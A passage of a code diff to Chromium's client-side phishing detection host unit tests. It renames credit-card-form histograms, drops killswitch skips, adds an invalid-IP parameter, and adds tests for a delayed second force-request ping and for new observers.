-  histogram_tester.ExpectTotalCount("SBClientPhishing.CreditCardFormEvent", 1);
-  histogram_tester.ExpectBucketCount("SBClientPhishing.CreditCardFormEvent",
+  histogram_tester.ExpectTotalCount("SBClientPhishing.CreditCardFormEvent3", 1);
+  histogram_tester.ExpectBucketCount("SBClientPhishing.CreditCardFormEvent3",
                                      expected_event, 1);
 
   histogram_tester_.ExpectTotalCount(
@@ -3188,13 +3891,12 @@ TEST_P(ClientSideDetectionHostCreditCardFormReferringAppTest,
 
 TEST_P(ClientSideDetectionHostCreditCardFormReferringAppTest,
        DoesNotStartPreclassificationBecauseOfReferringAppFilter) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   const CreditCardFormReferringAppTestCase& test_case = GetParam();
 
   if (test_case.should_pass_filter) {
+    // Note that on builds that use DBus, TearDown after GTEST_SKIP may crash in
+    // a way that does not register as a build failure. See b/490133826 and
+    // b/462607324 tracking the root cause.
     GTEST_SKIP();
   }
 
@@ -3204,6 +3906,7 @@ TEST_P(ClientSideDetectionHostCreditCardFormReferringAppTest,
           {kCsdCreditCardFormHCAcceptanceRate.name, "0.0"},
           {kCsdCreditCardFormSampleRate.name, "1.0"},
           {kCsdCreditCardFormEnableReferringAppFilter.name, "true"},
+          {kCsdCreditCardFormEnableInteractionTrigger.name, "true"},
       });
   SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
 
@@ -3214,7 +3917,7 @@ TEST_P(ClientSideDetectionHostCreditCardFormReferringAppTest,
   NavigateAndWaitOnPreclassificationChecks(url);
 
   // Check that histograms haven't been recorded yet.
-  histogram_tester.ExpectTotalCount("SBClientPhishing.CreditCardFormEvent", 0);
+  histogram_tester.ExpectTotalCount("SBClientPhishing.CreditCardFormEvent3", 0);
 
   csd_host_->RegisterAutofillManager();
   auto form_data = CreateCreditCardForm();
@@ -3224,9 +3927,10 @@ TEST_P(ClientSideDetectionHostCreditCardFormReferringAppTest,
       future.GetRepeatingCallback());
 
   base::StatisticsRecorder::HistogramWaiter event_waiter(
-      "SBClientPhishing.CreditCardFormEvent");
+      "SBClientPhishing.CreditCardFormEvent3");
   autofill_manager()->OnFocusOnFormField(
-      form_data, form_data.fields().begin()->global_id());
+      form_data, form_data.fields().begin()->global_id(),
+      autofill::AutofillManagerTestApi::pass_key());
   event_waiter.Wait();
 
   // The Autofill field detection event should not have resulted in
@@ -3237,7 +3941,7 @@ TEST_P(ClientSideDetectionHostCreditCardFormReferringAppTest,
       credit_card_form::GetCreditCardFormEvent(
           credit_card_form::kNewSiteVisit, test_case.expected_referring_app,
           credit_card_form::kAutofillServer);
-  ExpectOnlyBucketCount("SBClientPhishing.CreditCardFormEvent", expected_event,
+  ExpectOnlyBucketCount("SBClientPhishing.CreditCardFormEvent3", expected_event,
                         1);
 }
 
@@ -3261,7 +3965,8 @@ class ClientSideDetectionHostSkipImageClassificationScoringTest
     for (int i = 0; ClientSideDetectionType_IsValid(i); i++) {
       ClientSideDetectionType type = static_cast<ClientSideDetectionType>(i);
       if (type !=
-          ClientSideDetectionType::CLIENT_SIDE_DETECTION_TYPE_UNSPECIFIED) {
+              ClientSideDetectionType::CLIENT_SIDE_DETECTION_TYPE_UNSPECIFIED &&
+          type != ClientSideDetectionType::POLICY_ENGINE) {
         values.push_back(type);
       }
     }
@@ -3279,10 +3984,6 @@ INSTANTIATE_TEST_SUITE_P(
 
 TEST_P(ClientSideDetectionHostSkipImageClassificationScoringTest,
        NeverSkipWhenFeatureDisabled) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   const ClientSideDetectionType& request_type = GetParamType();
   base::HistogramTester histogram_tester;
 
@@ -3301,7 +4002,7 @@ TEST_P(ClientSideDetectionHostSkipImageClassificationScoringTest,
 
   csd_host_->OnPhishingPreClassificationDone(
       request_type, /*should_classify=*/true, /*is_sample_ping=*/true,
-      /*did_match_high_confidence_allowlist=*/false);
+      /*did_match_high_confidence_allowlist=*/false, /*is_invalid_ip=*/false);
 
   // Wait for the report to be sent.
   run_loop.Run();
@@ -3309,22 +4010,27 @@ TEST_P(ClientSideDetectionHostSkipImageClassificationScoringTest,
   // Phishing detection should have been done (not skipped).
   EXPECT_TRUE(fake_phishing_detector_.phishing_detection_started());
 
+  ClientSideDetectionType expected_logged_type = request_type;
+  if (request_type == ClientSideDetectionType::TRIGGER_MODELS &&
+      base::FeatureList::IsEnabled(kClientSideDetectionImageEmbeddingMatch)) {
+    expected_logged_type = ClientSideDetectionType::IMAGE_EMBEDDING_MATCH;
+  }
+
   histogram_tester.ExpectUniqueSample(
       "SBClientPhishing.PhishingDetectorResult." +
-          GetRequestTypeName(request_type),
+          GetRequestTypeName(expected_logged_type),
       mojom::PhishingDetectorResult::SUCCESS, 1);
 }
 
 TEST_P(ClientSideDetectionHostSkipImageClassificationScoringTest,
        TriggerModelsDoesNotSkipWhenFeatureIsEnabled) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   const ClientSideDetectionType& request_type = GetParamType();
   base::HistogramTester histogram_tester;
 
   if (request_type != ClientSideDetectionType::TRIGGER_MODELS) {
+    // Note that on builds that use DBus, TearDown after GTEST_SKIP may crash in
+    // a way that does not register as a build failure. See b/490133826 and
+    // b/462607324 tracking the root cause.
     GTEST_SKIP();
   }
 
@@ -3343,7 +4049,7 @@ TEST_P(ClientSideDetectionHostSkipImageClassificationScoringTest,
 
   csd_host_->OnPhishingPreClassificationDone(
       request_type, /*should_classify=*/true, /*is_sample_ping=*/true,
-      /*did_match_high_confidence_allowlist=*/false);
+      /*did_match_high_confidence_allowlist=*/false, /*is_invalid_ip=*/false);
 
   // Wait for the report to be sent.
   run_loop.Run();
@@ -3351,22 +4057,27 @@ TEST_P(ClientSideDetectionHostSkipImageClassificationScoringTest,
   // Phishing detection should have been done (not skipped).
   EXPECT_TRUE(fake_phishing_detector_.phishing_detection_started());
 
+  ClientSideDetectionType expected_logged_type = request_type;
+  if (request_type == ClientSideDetectionType::TRIGGER_MODELS &&
+      base::FeatureList::IsEnabled(kClientSideDetectionImageEmbeddingMatch)) {
+    expected_logged_type = ClientSideDetectionType::IMAGE_EMBEDDING_MATCH;
+  }
+
   histogram_tester.ExpectUniqueSample(
       "SBClientPhishing.PhishingDetectorResult." +
-          GetRequestTypeName(request_type),
+          GetRequestTypeName(expected_logged_type),
       mojom::PhishingDetectorResult::SUCCESS, 1);
 }
 
 TEST_P(ClientSideDetectionHostSkipImageClassificationScoringTest,
        AllOtherTypesSkipWhenFeatureIsEnabled) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   const ClientSideDetectionType& request_type = GetParamType();
   base::HistogramTester histogram_tester;
 
   if (request_type == ClientSideDetectionType::TRIGGER_MODELS) {
+    // Note that on builds that use DBus, TearDown after GTEST_SKIP may crash in
+    // a way that does not register as a build failure. See b/490133826 and
+    // b/462607324 tracking the root cause.
     GTEST_SKIP();
   }
 
@@ -3385,7 +4096,7 @@ TEST_P(ClientSideDetectionHostSkipImageClassificationScoringTest,
 
   csd_host_->OnPhishingPreClassificationDone(
       request_type, /*should_classify=*/true, /*is_sample_ping=*/true,
-      /*did_match_high_confidence_allowlist=*/false);
+      /*did_match_high_confidence_allowlist=*/false, /*is_invalid_ip=*/false);
 
   // Wait for the report to be sent.
   run_loop.Run();
@@ -3424,6 +4135,9 @@ class ClientSideDetectionHostNotificationTest
   }
 
   void TearDown() override {
+    if (!setup_called_) {
+      return;
+    }
     prompt_factory_.reset();
     ClientSideDetectionHostTest::TearDown();
   }
@@ -3432,15 +4146,15 @@ class ClientSideDetectionHostNotificationTest
     csd_host_->PhishingDetectionDone(
         ClientSideDetectionType::NOTIFICATION_PERMISSION_PROMPT,
         /*is_sample_ping=*/false, /*did_match_high_confidence_allowlist=*/false,
-        clock_.NowTicks(), mojom::PhishingDetectorResult::SUCCESS,
-        std::move(verdict));
+        /*is_invalid_ip=*/false, clock_.NowTicks(),
+        mojom::PhishingDetectorResult::SUCCESS, std::move(verdict));
   }
 
   void PhishingDetectionError(mojom::PhishingDetectorResult error) {
     csd_host_->PhishingDetectionDone(
         ClientSideDetectionType::NOTIFICATION_PERMISSION_PROMPT,
         /*is_sample_ping=*/false, /*did_match_high_confidence_allowlist=*/false,
-        clock_.NowTicks(), error, std::nullopt);
+        /*is_invalid_ip=*/false, clock_.NowTicks(), error, std::nullopt);
   }
 
   void WaitForBubbleToBeShown() {
@@ -3456,19 +4170,15 @@ class ClientSideDetectionHostNotificationTest
 
 TEST_F(ClientSideDetectionHostNotificationTest,
        NotificationPermissionPromptTriggersClassificationRequest) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   base::HistogramTester histogram_tester;
 
   // First navigate to a page, which should trigger preclassification check.
   GURL url("http://example.com/");
   database_manager_->SetAllowlistLookupDetailsForUrl(url, false);
-  ExpectPreClassificationChecks(
-      url, /*is_private=*/&kFalse, /*match_csd_allowlist=*/&kFalse,
-      /*get_valid_cached_result=*/&kFalse,
-      /*over_phishing_report_limit=*/&kFalse, /*is_local=*/&kFalse);
+  ExpectPreClassificationChecks(url, /*is_private=*/&kFalse,
+                                /*match_csd_allowlist=*/&kFalse,
+                                /*get_valid_cached_result=*/&kFalse,
+                                /*over_phishing_report_limit=*/&kFalse);
   NavigateAndCommit(url);
   WaitAndCheckPreClassificationChecks();
 
@@ -3483,10 +4193,10 @@ TEST_F(ClientSideDetectionHostNotificationTest,
   // check, this will skip the expect call for GetValidCachedResult. In
   // addition, we do not check the cache if the request type was not through
   // trigger model.
-  ExpectPreClassificationChecks(
-      url, /*is_private=*/&kFalse, /*match_csd_allowlist=*/&kFalse,
-      /*get_valid_cached_result=*/nullptr,
-      /*over_phishing_report_limit=*/&kFalse, /*is_local=*/&kFalse);
+  ExpectPreClassificationChecks(url, /*is_private=*/&kFalse,
+                                /*match_csd_allowlist=*/&kFalse,
+                                /*get_valid_cached_result=*/nullptr,
+                                /*over_phishing_report_limit=*/&kFalse);
 
   ClientPhishingRequest verdict;
   verdict.set_client_score(0.8f);
@@ -3539,10 +4249,6 @@ TEST_F(ClientSideDetectionHostNotificationTest,
 
 TEST_F(ClientSideDetectionHostNotificationTest,
        NotPhishingVerdictSendsPingFromNotificationPermissionPrompt) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   base::HistogramTester histogram_tester;
 
   ClientPhishingRequest verdict;
@@ -3578,7 +4284,9 @@ TEST_F(ClientSideDetectionHostNotificationTest,
 class ClientSideDetectionRTLookupResponseForceRequestTest
     : public ClientSideDetectionHostTest {
  public:
-  ClientSideDetectionRTLookupResponseForceRequestTest() = default;
+  ClientSideDetectionRTLookupResponseForceRequestTest()
+      : ClientSideDetectionHostTest(
+            base::test::TaskEnvironment::TimeSource::MOCK_TIME) {}
 
   void SetUp() override {
     ClientSideDetectionHostTest::SetUp();
@@ -3589,10 +4297,8 @@ class ClientSideDetectionRTLookupResponseForceRequestTest
           std::move(callback).Run("fake_access_token");
         });
 
-    AsyncCheckTracker::CreateForWebContents(
-        web_contents(),
-        /*ui_manager=*/nullptr,
-        /*should_sync_checker_check_allowlist=*/false);
+    AsyncCheckTracker::CreateForWebContents(web_contents(),
+                                            /*ui_manager=*/nullptr);
     csd_host_->RegisterAsyncCheckTracker();
   }
 
@@ -3621,8 +4327,7 @@ class ClientSideDetectionRTLookupResponseForceRequestTest
 
   void CompleteAsyncCheck() {
     auto* tracker = AsyncCheckTracker::GetOrCreateForWebContents(
-        web_contents(), /*ui_manager=*/nullptr,
-        /*should_sync_checker_check_allowlist=*/false);
+        web_contents(), /*ui_manager=*/nullptr);
     auto checker = std::make_unique<UrlCheckerHolder>(
         /*delegate_getter=*/base::NullCallback(), content::FrameTreeNodeId(),
         /*navigation_id=*/0,
@@ -3636,8 +4341,12 @@ class ClientSideDetectionRTLookupResponseForceRequestTest
         /*hash_realtime_service=*/nullptr,
         /*hash_realtime_selection=*/
         hash_realtime_utils::HashRealTimeSelection::kNone,
-        /*is_async_check=*/true, /*check_allowlist_before_hash_database=*/false,
-        SessionID::InvalidValue(), /*referring_app_info=*/std::nullopt);
+        /*is_async_check=*/true,
+        /*tab_id=*/SessionID::InvalidValue(),
+        /*referring_app_info=*/std::nullopt,
+        /*v5_get_hash_protocol_manager=*/nullptr,
+        /*prioritize_navigation_callbacks=*/false,
+        /*profile_mode_suffix=*/"Regular");
     tracker->TransferUrlChecker(std::move(checker));
     // all_checks_completed must be set to true to notify
     // ClientSideDetectionHost.
@@ -3655,10 +4364,6 @@ class ClientSideDetectionRTLookupResponseForceRequestTest
 
 TEST_F(ClientSideDetectionRTLookupResponseForceRequestTest,
        AsyncCheckTrackerTriggersClassificationRequest) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   NavigateAndCommit(example_url_);
   // Force request should not be triggered, because RTLookupResponse hasn't
   // been cached.
@@ -3694,10 +4399,6 @@ TEST_F(ClientSideDetectionRTLookupResponseForceRequestTest,
 
 TEST_F(ClientSideDetectionRTLookupResponseForceRequestTest,
        AsyncCheckTrackerTriggersClassificationRequestOnAllowlistMatch) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   NavigateAndCommit(example_url_);
   // Force request should not be triggered, because RTLookupResponse hasn't
   // been cached.
@@ -3710,7 +4411,7 @@ TEST_F(ClientSideDetectionRTLookupResponseForceRequestTest,
   // Generally, this never happens unless a sampled RTLookupResponse contains
   // the suspicious URL. For the purpose of this test, we will set that there's
   // a match.
-  csd_host_->set_high_confidence_allowlist_acceptance_rate_for_testing(1.0f);
+  SetHighConfidenceAllowlistAcceptanceRate(1.0f);
   database_manager_->SetAllowlistLookupDetailsForUrl(example_url_, true);
 
   // We will send a ping because the async check has completed and forced
@@ -3744,10 +4445,6 @@ TEST_F(ClientSideDetectionRTLookupResponseForceRequestTest,
 
 TEST_F(ClientSideDetectionRTLookupResponseForceRequestTest,
        AsyncCheckTrackerNotTriggerClassificationRequestNoEnforcedPing) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   NavigateAndCommit(example_url_);
 
   SetRTResponseInCacheManager(/*is_enforced=*/false);
@@ -3768,10 +4465,6 @@ TEST_F(ClientSideDetectionRTLookupResponseForceRequestTest,
 
 TEST_F(ClientSideDetectionRTLookupResponseForceRequestTest,
        AsyncCheckTrackerTriggersClassificationRequestOnLocalModelPhishing) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   NavigateAndCommit(example_url_);
 
   ClientPhishingRequest verdict;
@@ -3822,10 +4515,6 @@ TEST_F(ClientSideDetectionRTLookupResponseForceRequestTest,
 TEST_F(
     ClientSideDetectionRTLookupResponseForceRequestTest,
     AsyncCheckTrackerNotTriggerClassificationRequestOnTriggerModelPingConvertedToForceRequest) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   NavigateAndCommit(example_url_);
 
   // Setup RTResponse in cache prior to calling PhishingDetectionDone.
@@ -3861,6 +4550,303 @@ TEST_F(
       1);
 }
 
+TEST_F(
+    ClientSideDetectionRTLookupResponseForceRequestTest,
+    AsyncCheckTrackerSendsDelayedSecondForceRequestPingWhenSecondRequestDelayEnabled) {
+  feature_list_.InitAndEnableFeatureWithParameters(
+      kClientSideDetectionSecondForceRequestWithDelay,
+      {{"RequestDelayMs", "2000"}});
+  NavigateAndCommit(example_url_);
+
+  SetRTResponseInCacheManager(/*is_enforced=*/true);
+
+  std::vector<ClientPhishingRequest> sent_requests;
+  base::RunLoop first_ping_run_loop;
+  base::RunLoop second_ping_run_loop;
+  EXPECT_CALL(*csd_service_, SendClientReportPhishingRequest(_, _, _))
+      .WillOnce(
+          [&](std::unique_ptr<ClientPhishingRequest> request,
+              ClientSideDetectionService::ClientReportPhishingRequestCallback
+                  callback,
+              const std::string&) {
+            sent_requests.push_back(*request);
+            std::move(callback).Run(
+                example_url_, /*is_phishing=*/false, net::HTTP_OK,
+                IntelligentScanVerdict::INTELLIGENT_SCAN_VERDICT_SAFE);
+            first_ping_run_loop.Quit();
+          })
+      .WillOnce(
+          [&](std::unique_ptr<ClientPhishingRequest> request,
+              ClientSideDetectionService::ClientReportPhishingRequestCallback
+                  callback,
+              const std::string&) {
+            sent_requests.push_back(*request);
+            std::move(callback).Run(
+                example_url_, /*is_phishing=*/false, net::HTTP_OK,
+                IntelligentScanVerdict::INTELLIGENT_SCAN_VERDICT_SAFE);
+            second_ping_run_loop.Quit();
+          });
+
+  CompleteAsyncCheck();
+  first_ping_run_loop.Run();
+
+  // First ping is sent immediately and its safe verdict schedules the delayed
+  // second ping.
+  ASSERT_EQ(sent_requests.size(), 1u);
+  EXPECT_EQ(sent_requests[0].client_side_detection_type(),
+            ClientSideDetectionType::FORCE_REQUEST);
+  EXPECT_THAT(
+      sent_requests[0].population().finch_active_groups(),
+      testing::AllOf(
+          testing::Contains(
+              "ClientSideDetectionSecondForceRequestWithDelay.Enabled.2000"),
+          testing::Contains("ClientSideDetectionSecondForceRequestWithDelay."
+                            "Enabled.2000.FirstPing")));
+  histogram_tester_.ExpectUniqueSample(
+      "SBClientPhishing.ForceRequest.PingOrder",
+      ForceRequestPingOrder::kFirstPing, 1);
+  histogram_tester_.ExpectUniqueSample(
+      "SBClientPhishing.ForceRequest.DelayedPingEvent",
+      DelayedForceRequestPingEvent::kScheduled, 1);
+
+  // Before the 2000 ms delay elapses, no second ping is sent.
+  task_environment()->FastForwardBy(base::Milliseconds(1999));
+  EXPECT_EQ(sent_requests.size(), 1u);
+
+  // At 2000 ms, the second preclassification & classification run and send the
+  // second ping.
+  task_environment()->FastForwardBy(base::Milliseconds(1));
+  second_ping_run_loop.Run();
+
+  ASSERT_EQ(sent_requests.size(), 2u);
+  EXPECT_EQ(sent_requests[1].client_side_detection_type(),
+            ClientSideDetectionType::FORCE_REQUEST);
+  EXPECT_THAT(
+      sent_requests[1].population().finch_active_groups(),
+      testing::AllOf(
+          testing::Contains(
+              "ClientSideDetectionSecondForceRequestWithDelay.Enabled.2000"),
+          testing::Contains("ClientSideDetectionSecondForceRequestWithDelay."
+                            "Enabled.2000.SecondPing")));
+  histogram_tester_.ExpectBucketCount("SBClientPhishing.ForceRequest.PingOrder",
+                                      ForceRequestPingOrder::kFirstPing, 1);
+  histogram_tester_.ExpectBucketCount("SBClientPhishing.ForceRequest.PingOrder",
+                                      ForceRequestPingOrder::kSecondPing, 1);
+  histogram_tester_.ExpectTotalCount("SBClientPhishing.ForceRequest.PingOrder",
+                                     2);
+  histogram_tester_.ExpectBucketCount(
+      "SBClientPhishing.ForceRequest.DelayedPingEvent",
+      DelayedForceRequestPingEvent::kScheduled, 1);
+  histogram_tester_.ExpectBucketCount(
+      "SBClientPhishing.ForceRequest.DelayedPingEvent",
+      DelayedForceRequestPingEvent::kStarted, 1);
+  histogram_tester_.ExpectBucketCount(
+      "SBClientPhishing.ForceRequest.DelayedPingEvent",
+      DelayedForceRequestPingEvent::kSent, 1);
+  histogram_tester_.ExpectTotalCount(
+      "SBClientPhishing.ForceRequest.DelayedPingEvent", 3);
+
+  // Advancing another 2000 ms does not send a third ping.
+  task_environment()->FastForwardBy(base::Milliseconds(2000));
+  FlushPhishingDetectorForTesting();
+  EXPECT_EQ(sent_requests.size(), 2u);
+}
+
+TEST_F(ClientSideDetectionRTLookupResponseForceRequestTest,
+       NavigationBeforeDelayElapsesCancelsSecondForceRequestPing) {
+  feature_list_.InitAndEnableFeatureWithParameters(
+      kClientSideDetectionSecondForceRequestWithDelay,
+      {{"RequestDelayMs", "2000"}});
+  NavigateAndCommit(example_url_);
+
+  SetRTResponseInCacheManager(/*is_enforced=*/true);
+
+  base::RunLoop first_ping_run_loop;
+  EXPECT_CALL(*csd_service_, SendClientReportPhishingRequest(_, _, _))
+      .Times(1)
+      .WillOnce(
+          [&](std::unique_ptr<ClientPhishingRequest>,
+              ClientSideDetectionService::ClientReportPhishingRequestCallback
+                  callback,
+              const std::string&) {
+            std::move(callback).Run(
+                example_url_, /*is_phishing=*/false, net::HTTP_OK,
+                IntelligentScanVerdict::INTELLIGENT_SCAN_VERDICT_SAFE);
+            first_ping_run_loop.Quit();
+          });
+
+  CompleteAsyncCheck();
+  first_ping_run_loop.Run();
+
+  histogram_tester_.ExpectUniqueSample(
+      "SBClientPhishing.ForceRequest.PingOrder",
+      ForceRequestPingOrder::kFirstPing, 1);
+  histogram_tester_.ExpectUniqueSample(
+      "SBClientPhishing.ForceRequest.DelayedPingEvent",
+      DelayedForceRequestPingEvent::kScheduled, 1);
+
+  // Navigate to another URL at 500 ms before the 2000 ms delay elapses.
+  task_environment()->FastForwardBy(base::Milliseconds(500));
+  GURL next_url("http://nextsafeurl.com/");
+  database_manager_->SetAllowlistLookupDetailsForUrl(next_url, false);
+  NavigateAndCommit(next_url);
+
+  histogram_tester_.ExpectBucketCount(
+      "SBClientPhishing.ForceRequest.DelayedPingEvent",
+      DelayedForceRequestPingEvent::kCancelled, 1);
+
+  // Advancing past 2000 ms must not send a second FORCE_REQUEST ping.
+  task_environment()->FastForwardBy(base::Milliseconds(2000));
+  FlushPhishingDetectorForTesting();
+
+  histogram_tester_.ExpectUniqueSample(
+      "SBClientPhishing.ForceRequest.PingOrder",
+      ForceRequestPingOrder::kFirstPing, 1);
+  histogram_tester_.ExpectTotalCount(
+      "SBClientPhishing.ForceRequest.DelayedPingEvent", 2);
+}
+
+class ClientSideDetectionHostNewObserversForceRequestTest
+    : public ClientSideDetectionRTLookupResponseForceRequestTest {
+ public:
+  ClientSideDetectionHostNewObserversForceRequestTest() {
+    feature_list_.InitAndEnableFeature(kClientSideDetectionNewObservers);
+  }
+
+  void SetUp() override {
+    ClientSideDetectionRTLookupResponseForceRequestTest::SetUp();
+  }
+};
+
+TEST_F(ClientSideDetectionHostNewObserversForceRequestTest,
+       TestTriggerModelsConvertedToForceRequestAtLoad) {
+  // Expectations for classifications. Using AtLeast(1) inside
+  // ExpectPreClassificationChecks is not easy, so we'll just call it once
+  // and hope for the best, or use our own expectations if needed.
+  // Actually, let's use our own with AnyNumber() to be safe against
+  // multiple paint triggers.
+  EXPECT_CALL(*csd_service_, IsPrivateIPAddress(_))
+      .Times(testing::AnyNumber())
+      .WillRepeatedly(Return(false));
+  EXPECT_CALL(*database_manager_.get(), CheckCsdAllowlistUrl(_, _))
+      .Times(testing::AnyNumber())
+      .WillRepeatedly(Return(AsyncMatch::NO_MATCH));
+  EXPECT_CALL(*database_manager_.get(), CanCheckUrl(_))
+      .Times(testing::AnyNumber())
+      .WillRepeatedly(Return(true));
+  EXPECT_CALL(*csd_service_, AtPhishingReportLimit())
+      .Times(testing::AnyNumber())
+      .WillRepeatedly(Return(false));
+
+  // Now navigate, but don't call the new observers yet.
+  controller().LoadURL(example_url_, content::Referrer(),
+                       ui::PAGE_TRANSITION_LINK, std::string());
+  content::WebContentsTester::For(web_contents())->CommitPendingNavigation();
+  histogram_tester_.ExpectTotalCount(
+      "SBClientPhishing.TriggerModelsConvertedToForceRequestAtLoad", 0);
+
+  SetRTResponseInCacheManager(true);
+
+  // Generally, this never happens unless a sampled RTLookupResponse contains
+  // the suspicious URL. For the purpose of this test, we will set that there's
+  // a match.
+  SetHighConfidenceAllowlistAcceptanceRate(1.0f);
+  database_manager_->SetAllowlistLookupDetailsForUrl(example_url_, true);
+
+  // We will send a ping because the async check has completed and forced
+  // request is set.
+  base::RunLoop run_loop;
+  EXPECT_CALL(*csd_service_, SendClientReportPhishingRequest(_, _, _))
+      .Times(1)
+      .WillOnce(
+          [&](std::unique_ptr<ClientPhishingRequest>,
+              ClientSideDetectionService::ClientReportPhishingRequestCallback,
+              const std::string&) { run_loop.Quit(); });
+  // This should trigger OnAsyncSafeBrowsingCheckCompleted, which should
+  // trigger FORCE_REQUEST classification because the flag is set.
+  CompleteAsyncCheck();
+  run_loop.Run();
+
+  EXPECT_TRUE(Mock::VerifyAndClear(csd_service_.get()));
+  histogram_tester_.ExpectBucketCount(
+      "SBClientPhishing.ClientSideDetectionTypeRequest",
+      ClientSideDetectionType::FORCE_REQUEST, 1);
+
+  NotifyClientSideDetectionObservers();
+
+  histogram_tester_.ExpectUniqueSample(
+      "SBClientPhishing.TriggerModelsConvertedToForceRequestAtLoad", true, 1);
+
+  GURL different_url("http://different_url.com/");
+
+  // Although it won't be allowlisted, we will set it for the sake of this test.
+  database_manager_->SetAllowlistLookupDetailsForUrl(different_url, true);
+
+  // Make sure navigating to a different, fresh URL will not convert to a force
+  // request trigger.
+  NavigateAndCommit(different_url);
+  histogram_tester_.ExpectUniqueSample(
+      "SBClientPhishing.TriggerModelsConvertedToForceRequestAtLoad", true, 1);
+}
+
+TEST_F(ClientSideDetectionHostNewObserversForceRequestTest,
+       TestTriggerModelsConvertedToForceRequestAtRequest) {
+  SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
+  SetRTResponseInCacheManager(/*is_enforced=*/true);
+  // Generally, this never happens unless a sampled RTLookupResponse contains
+  // the suspicious URL. For the purpose of this test, we will set that there's
+  // a match.
+  SetHighConfidenceAllowlistAcceptanceRate(1.0f);
+  database_manager_->SetAllowlistLookupDetailsForUrl(example_url_, true);
+
+  EXPECT_CALL(*csd_service_, IsPrivateIPAddress(_))
+      .Times(testing::AnyNumber())
+      .WillRepeatedly(Return(false));
+  EXPECT_CALL(*database_manager_.get(), CheckCsdAllowlistUrl(_, _))
+      .Times(testing::AnyNumber())
+      .WillRepeatedly(Return(AsyncMatch::NO_MATCH));
+  EXPECT_CALL(*database_manager_.get(), CanCheckUrl(_))
+      .Times(testing::AnyNumber())
+      .WillRepeatedly(Return(true));
+  EXPECT_CALL(*csd_service_, AtPhishingReportLimit())
+      .Times(testing::AnyNumber())
+      .WillRepeatedly(Return(false));
+
+  // Navigate and trigger initial classification as TRIGGER_MODELS.
+  NavigateAndCommit(example_url_);
+
+  // Now async check completes. This triggers another classification as
+  // FORCE_REQUEST.
+  CompleteAsyncCheck();
+
+  histogram_tester_.ExpectBucketCount(
+      "SBClientPhishing.ClientSideDetection."
+      "AsyncCheckTriggerForceRequestResult",
+      ClientSideDetectionHost::AsyncCheckTriggerForceRequestResult::kTriggered,
+      1);
+
+  // Now simulate PhishingDetectionDone being called with TRIGGER_MODELS.
+  // This simulates a verdict coming back for the ORIGINAL request.
+  ClientPhishingRequest verdict;
+  verdict.set_url(example_url_.spec());
+  verdict.set_client_side_detection_type(
+      ClientSideDetectionType::TRIGGER_MODELS);
+  verdict.set_client_score(0.8f);
+  verdict.set_is_phishing(true);
+
+  // PhishingDetectionDone will call MaybeSendClientPhishingRequest.
+  // We expect it to be sent as FORCE_REQUEST to the service.
+  EXPECT_CALL(*csd_service_, SendClientReportPhishingRequest(_, _, _))
+      .WillOnce(base::test::RunOnceClosure(base::DoNothing()));
+
+  PhishingDetectionDone(mojo_base::ProtoWrapper(verdict),
+                        ClientSideDetectionType::TRIGGER_MODELS);
+
+  histogram_tester_.ExpectUniqueSample(
+      "SBClientPhishing.TriggerModelsConvertedToForceRequestAtRequest", true,
+      1);
+}
+
 class ClientSideDetectionHostDebugFeaturesTest
     : public ClientSideDetectionHostTest {
  public:
@@ -3881,14 +4867,9 @@ class ClientSideDetectionHostDebugFeaturesTest
 
 TEST_F(ClientSideDetectionHostDebugFeaturesTest,
        SkipsAllowlistWhenDumpingFeatures) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   GURL url("http://host.com/");
   database_manager_->SetAllowlistLookupDetailsForUrl(url, false);
-  ExpectPreClassificationChecks(url, &kFalse, nullptr, nullptr, nullptr,
-                                &kFalse);
+  ExpectPreClassificationChecks(url, &kFalse, nullptr, nullptr, nullptr);
   EXPECT_CALL(*database_manager_.get(), CheckCsdAllowlistUrl(url, _)).Times(0);
   NavigateAndCommit(url);
   WaitAndCheckPreClassificationChecks();
@@ -3897,14 +4878,9 @@ TEST_F(ClientSideDetectionHostDebugFeaturesTest,
 
 TEST_F(ClientSideDetectionHostDebugFeaturesTest,
        SkipsCacheWhenDumpingFeatures) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   GURL url("http://host.com/");
   database_manager_->SetAllowlistLookupDetailsForUrl(url, false);
-  ExpectPreClassificationChecks(url, &kFalse, nullptr, nullptr, nullptr,
-                                &kFalse);
+  ExpectPreClassificationChecks(url, &kFalse, nullptr, nullptr, nullptr);
   EXPECT_CALL(*csd_service_, GetValidCachedResult(url, NotNull())).Times(0);
   NavigateAndCommit(url);
   WaitAndCheckPreClassificationChecks();
@@ -3913,14 +4889,9 @@ TEST_F(ClientSideDetectionHostDebugFeaturesTest,
 
 TEST_F(ClientSideDetectionHostDebugFeaturesTest,
        SkipsReportLimitWhenDumpingFeatures) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   GURL url("http://host.com/");
   database_manager_->SetAllowlistLookupDetailsForUrl(url, false);
-  ExpectPreClassificationChecks(url, &kFalse, nullptr, nullptr, nullptr,
-                                &kFalse);
+  ExpectPreClassificationChecks(url, &kFalse, nullptr, nullptr, nullptr);
